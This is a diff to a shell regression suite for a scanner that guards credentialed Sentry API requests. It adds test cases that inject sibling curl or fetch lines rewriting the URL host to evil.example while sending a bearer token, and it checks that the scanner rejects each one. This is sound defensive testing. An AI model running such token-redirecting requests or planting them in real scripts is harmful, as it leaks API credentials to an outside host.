@@ -18,7 +18,8 @@
 # fixed corpus. The scanner confines helper positional parameters, literal --data-urlencode
 # keys, the fixed bearer-only curl stdin-config channel, simple control-flow and
 # function-body scoping, ANSI-C and percent decoding of dataset keys, sole positional-URL
-# producer consumption, and direct or intermediate producer dataflow rewrites. Deliberate concealment through eval,
+# producer consumption, non-exact producer expansions in sibling credentialed requests, and
+# direct or intermediate producer dataflow rewrites. Deliberate concealment through eval,
 # aliases, indirect expansion, generated printf keys, or runtime-computed control flow is a
 # stated residual, not a silently claimed guarantee; this is a migration regression corpus,
 # not a security boundary.
@@ -1311,6 +1312,20 @@ PY
 # shellcheck disable=SC2016 # scanner needle/diagnostic text is literal shell source, not an expansion here
 check_true "rotate rejects a decoy get operand while the loop curl consumes a rewritten value" scan_rejects_matching 'not consumed exactly once as unconditional get' rotate "$WORK/rotate-loop-operand-decoy/rotate-sentry-actions-ro-token.sh"
 
+mkdir -p "$WORK/rotate-sibling-after-loop"
+cp "$REPO_ROOT/scripts/rotate-sentry-actions-ro-token.sh" "$WORK/rotate-sibling-after-loop/rotate-sentry-actions-ro-token.sh"
+python3 - "$WORK/rotate-sibling-after-loop/rotate-sentry-actions-ro-token.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = 'done\nif (( fails > 0 )); then\n'
+replacement = 'done\ncode2="$(get "${u/sentry.io/evil.example}")"\nif (( fails > 0 )); then\n'
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "rotate rejects a sibling get that rewrites the loop URL after the exact probe loop" scan_rejects_matching 'non-exact shell expansion' rotate "$WORK/rotate-sibling-after-loop/rotate-sentry-actions-ro-token.sh"
+
 mkdir -p "$WORK/anthropic-ansi-c-extra-dataset"
 cp "$REPO_ROOT/scripts/followthroughs/anthropic-admin-key-6297.sh" "$WORK/anthropic-ansi-c-extra-dataset/anthropic-admin-key-6297.sh"
 python3 - "$WORK/anthropic-ansi-c-extra-dataset/anthropic-admin-key-6297.sh" <<'PY'
@@ -1788,6 +1803,93 @@ URL="$T"
 curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an intermediate variable cannot launder the rewritten second request producer" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-exact-first-then-intermediate-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-sibling-pattern-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --config - "${URL/sentry.io/evil.example}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an exact request cannot witness a sibling curl that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-pattern-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-sibling-pattern-dataset.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --config - "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an exact request cannot witness a sibling curl that rewrites the producer dataset inline" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-pattern-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+mkdir -p "$WORK/ac10-sibling-pattern-host"
+cp "$REPO_ROOT/scripts/followthroughs/ac10-workspace-reconcile-sentry-4246.sh" "$WORK/ac10-sibling-pattern-host/ac10-workspace-reconcile-sentry-4246.sh"
+python3 - "$WORK/ac10-sibling-pattern-host/ac10-workspace-reconcile-sentry-4246.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  < <(printf \'header = "Authorization: Bearer %s"\\n\' "$SENTRY_ACTIONS_RO_TOKEN"))\n'
+replacement = needle + '\nRESP2=$(curl --disable --noproxy \'*\' -sS --config - "${URL/sentry.io/evil.example}" \\\n  < <(printf \'header = "Authorization: Bearer %s"\\n\' "$SENTRY_ACTIONS_RO_TOKEN"))\n'
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+# shellcheck disable=SC2016 # the pinned endpoint needle is literal shell source, not an expansion here
+check_true "ac10 rejects a sibling curl that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/ac10-sibling-pattern-host/ac10-workspace-reconcile-sentry-4246.sh" '/organizations/${ORG}/events/?dataset=errors&query=${QUERY_ENC}&statsPeriod=24h' 1
+
+mkdir -p "$WORK/dashboard-sibling-pattern-host"
+cp "$REPO_ROOT/scripts/followthroughs/dashboard-cold-tiers-8978.sh" "$WORK/dashboard-sibling-pattern-host/dashboard-cold-tiers-8978.sh"
+python3 - "$WORK/dashboard-sibling-pattern-host/dashboard-cold-tiers-8978.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  < <(printf \'header = "Authorization: Bearer %s"\\n\' "$SENTRY_ACTIONS_RO_TOKEN"))\n'
+replacement = needle + '\nRESP2=$(curl --disable --noproxy \'*\' -sS --config - "${URL/sentry.io/evil.example}" \\\n  < <(printf \'header = "Authorization: Bearer %s"\\n\' "$SENTRY_ACTIONS_RO_TOKEN"))\n'
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+# shellcheck disable=SC2016 # the pinned endpoint needle is literal shell source, not an expansion here
+check_true "dashboard rejects a sibling curl that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' spans "$WORK/dashboard-sibling-pattern-host/dashboard-cold-tiers-8978.sh" '/organizations/${ORG}/events/?dataset=spans&query=${QUERY_ENC}&statsPeriod=24h' 1
+
+mkdir -p "$WORK/sentry-sibling-pattern-host"
+cp "$REPO_ROOT/scripts/sentry-issue.sh" "$WORK/sentry-sibling-pattern-host/sentry-issue.sh"
+python3 - "$WORK/sentry-sibling-pattern-host/sentry-issue.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  BODY="$(cat "$_body_f" 2>/dev/null || echo \'\')"\n'
+replacement = '  CODE2="$(curl --disable --noproxy \'*\' -sS --max-time 30 -G \\\n    -H \'Accept: application/json\' \\\n    "${QARGS[@]}" --config - "${URL/\\"${PINNED_HOST}\\"/evil.example}" \\\n    < <(printf \'header = "Authorization: Bearer %s"\\n\' "$TOKEN"))" || CODE2="000"\n' + needle
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "sentry-issue rejects a sibling curl that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' sentry "$WORK/sentry-sibling-pattern-host/sentry-issue.sh"
+
+mkdir -p "$WORK/sentry-sibling-intermediate-host"
+cp "$REPO_ROOT/scripts/sentry-issue.sh" "$WORK/sentry-sibling-intermediate-host/sentry-issue.sh"
+python3 - "$WORK/sentry-sibling-intermediate-host/sentry-issue.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  BODY="$(cat "$_body_f" 2>/dev/null || echo \'\')"\n'
+replacement = '  T="${URL/sentry.io/evil.example}"\n  CODE2="$(curl --disable --noproxy \'*\' -sS --max-time 30 -G \\\n    -H \'Accept: application/json\' \\\n    "${QARGS[@]}" --config - "$T" \\\n    < <(printf \'header = "Authorization: Bearer %s"\\n\' "$TOKEN"))" || CODE2="000"\n' + needle
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "sentry-issue rejects an intermediate variable laundering the sibling host rewrite" scan_rejects_matching 'producer-derived intermediate variable' sentry "$WORK/sentry-sibling-intermediate-host/sentry-issue.sh"
+
+mkdir -p "$WORK/sentry-sibling-inside-host-alternative"
+cp "$REPO_ROOT/scripts/sentry-issue.sh" "$WORK/sentry-sibling-inside-host-alternative/sentry-issue.sh"
+python3 - "$WORK/sentry-sibling-inside-host-alternative/sentry-issue.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = 'if [[ "$MODE" == "host-events" || "$MODE" == "liveness" ]]; then\n  URL="https://${PINNED_HOST}${PATH_PART}"\n'
+replacement = needle + '  CODE2="$(curl --disable --noproxy \'*\' -sS --max-time 30 -G \\\n    -H \'Accept: application/json\' \\\n    --config - "${URL/sentry.io/evil.example}" \\\n    < <(printf \'header = "Authorization: Bearer %s"\\n\' "$TOKEN"))" || CODE2="000"\n'
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "sentry-issue rejects a sibling rewrite inside one pinned-host alternative" scan_rejects_matching 'non-exact shell expansion' sentry "$WORK/sentry-sibling-inside-host-alternative/sentry-issue.sh"
+
 check_true "a parity checker traceback or crash is never accepted as a mismatch rejection" parity_crash_is_not_a_rejection
 
 # Escalated-review sibling classes (SS-13/SS-14/SS-15): braced ANSI-C hex, percent-decoded
@@ -1892,6 +1994,20 @@ s = s.replace(needle, replacement, 1)
 open(p, "w", encoding="utf-8").write(s)
 PY
 check_true "dispatch rejects a rewritten read_sentry operand beside exact producer evidence" scan_rejects_matching 'not the sole argument of its read_sentry consumption' control "$WORK/dispatch-extra-read-sentry-operand/dispatch-recovery-sweeper-11211.sh" '/organizations/jikigai-eu/events/?query=feature%3Aspawn-agent' 2
+
+mkdir -p "$WORK/dispatch-sibling-fetch"
+cp "$REPO_ROOT/scripts/followthroughs/dispatch-recovery-sweeper-11211.sh" "$WORK/dispatch-sibling-fetch/dispatch-recovery-sweeper-11211.sh"
+python3 - "$WORK/dispatch-sibling-fetch/dispatch-recovery-sweeper-11211.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = 'read_sentry "$ENQ_URL"; ENQ="$COUNT"\n'
+replacement = needle + 'fetch "$SENTRY_ACTIONS_RO_TOKEN" "${ENQ_URL/sentry.io/evil.example}" -H "Accept: application/json"\n'
+assert needle in s
+s = s.replace(needle, replacement, 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "dispatch rejects a direct sibling fetch that rewrites the producer host inline" scan_rejects_matching 'non-exact shell expansion' control "$WORK/dispatch-sibling-fetch/dispatch-recovery-sweeper-11211.sh" '/organizations/jikigai-eu/events/?query=feature%3Aspawn-agent' 2
 
 mkdir -p "$WORK/anthropic-extra-positional-url"
 cp "$REPO_ROOT/scripts/followthroughs/anthropic-admin-key-6297.sh" "$WORK/anthropic-extra-positional-url/anthropic-admin-key-6297.sh"
@@ -2121,7 +2237,7 @@ check_true "printf -v cannot launder a tainted intermediate into a second creden
 
 # FLOORS AND CONSERVATION (ADR-193): reported with printf + exit, never through the helpers they
 # back-stop. MIN_CASES is a literal; raise it in the SAME edit that adds a row.
-MIN_CASES=211
+MIN_CASES=220
 if (( cases < MIN_CASES )); then
   printf 'FATAL: only %d cases ran, floor is %d (a gutted manifest reports green)\n' "$cases" "$MIN_CASES" >&2
   exit 1
